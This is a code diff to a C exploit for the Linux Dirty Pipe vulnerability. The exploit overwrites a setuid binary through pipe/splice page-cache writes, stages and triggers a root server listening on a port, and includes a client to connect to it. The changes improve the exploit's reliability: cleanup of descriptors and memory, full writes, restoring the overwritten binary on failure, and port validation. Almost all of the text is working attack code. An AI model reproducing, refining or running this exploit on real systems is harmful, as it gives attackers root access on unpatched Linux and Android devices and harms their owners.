@@ -41,6 +41,10 @@
 #define PAGE_SIZE 4096
 #endif
 
+static int valid_port(int port) {
+    return port > 0 && port <= 65535;
+}
+
 /* ---- Dirty Pipe primitive (Kellermann) --------------------------------- */
 static void prepare_pipe(int p[2]) {
     if (pipe(p)) _exit(100);
@@ -68,14 +72,24 @@ static int dp_write_at(const char *filename, loff_t offset,
     if (fd < 0) { perror("open"); return -1; }
     struct stat st;
     if (fstat(fd, &st) < 0 || (loff_t)(offset + (loff_t)len) > st.st_size) {
-        fprintf(stderr, "file too small\n"); close(fd); return -1;
+        fprintf(stderr, "file too small\n");
+        close(fd);
+        return -1;
     }
     int p[2];
     prepare_pipe(p);
     --offset;
     ssize_t n = splice(fd, &offset, p[1], NULL, 1, 0);
-    if (n != 1) { fprintf(stderr, "splice failed\n"); return -1; }
+    if (n != 1) {
+        fprintf(stderr, "splice failed\n");
+        close(p[0]);
+        close(p[1]);
+        close(fd);
+        return -1;
+    }
     n = write(p[1], data, len);
+    close(p[0]);
+    close(p[1]);
     close(fd);
     if (n != (ssize_t)len) { fprintf(stderr, "short write\n"); return -1; }
     return 0;
@@ -94,26 +108,55 @@ static int stage(const char *suid_path, int port, const char *server_path) {
     if (lseek(fd, 1, SEEK_SET) < 0 || read(fd, orig, sizeof(stub_elfcode)) != (ssize_t)sizeof(stub_elfcode)) {
         fprintf(stderr, "run-as too small for stub (%u bytes clobbered)\n",
                 (unsigned)sizeof(stub_elfcode));
-        free(orig); close(fd); return 1;
+        free(orig);
+        close(fd);
+        return 1;
     }
     close(fd);
 
     /* 2. stage the root server */
     fd = open(server_path, O_WRONLY | O_CREAT | O_TRUNC, 0755);
-    if (fd < 0) { perror("ssrv open"); return 1; }
-    ssize_t w = write(fd, ssrv_bytes, sizeof(ssrv_bytes));
+    if (fd < 0) { perror("ssrv open"); free(orig); return 1; }
+    size_t total = sizeof(ssrv_bytes);
+    ssize_t off = 0;
+    while (off < (ssize_t)total) {
+        ssize_t w = write(fd, ssrv_bytes + off, total - (size_t)off);
+        if (w < 0) {
+            perror("ssrv write");
+            close(fd);
+            free(orig);
+            return 1;
+        }
+        if (w == 0) {
+            fprintf(stderr, "ssrv write stalled\n");
+            close(fd);
+            free(orig);
+            return 1;
+        }
+        off += w;
+    }
     close(fd);
     chmod(server_path, 0755);
-    if (w != (ssize_t)sizeof(ssrv_bytes)) { fprintf(stderr, "ssrv write failed\n"); return 1; }
 
     /* 3. inject the stub into run-as */
     printf("[+] injecting stub into %s\n", suid_path);
-    if (dp_write_at(suid_path, 1, stub_elfcode, sizeof(stub_elfcode)) != 0) return 1;
+    if (dp_write_at(suid_path, 1, stub_elfcode, sizeof(stub_elfcode)) != 0) {
+        free(orig);
+        return 1;
+    }
 
     /* 4. exec run-as; the stub hands argv[1] (port) to the server */
     printf("[+] triggering run-as (port %d) ...\n", port);
     pid_t pid = fork();
-    if (pid < 0) return 1;
+    if (pid < 0) {
+        fprintf(stderr, "fork failed\n");
+        printf("[+] restoring %s\n", suid_path);
+        if (dp_write_at(suid_path, 1, orig, sizeof(stub_elfcode)) != 0) {
+            fprintf(stderr, "restore failed!\n");
+        }
+        free(orig);
+        return 1;
+    }
     if (pid == 0) {
         char *av[] = {(char *)suid_path, portstr, (char *)server_path, NULL};
         char *ep[] = {NULL};
@@ -184,6 +227,10 @@ static int client(int port) {
 int main(int argc, char **argv) {
     if (argc >= 2 && strcmp(argv[1], "--client") == 0) {
         int port = argc > 2 ? atoi(argv[2]) : DEFAULT_PORT;
+        if (!valid_port(port)) {
+            fprintf(stderr, "invalid port %d (use 1-65535)\n", port);
+            return 1;
+        }
         return client(port);
     }
     if (argc < 2) {
@@ -194,7 +241,7 @@ int main(int argc, char **argv) {
         return 1;
     }
     int port = argc > 2 ? atoi(argv[2]) : DEFAULT_PORT;
-    if (port <= 0 || port > 65535) port = DEFAULT_PORT;
+    if (!valid_port(port)) port = DEFAULT_PORT;
     const char *srv = argc > 3 ? argv[3] : SERVER_PATH;
     return stage(argv[1], port, srv);
 }
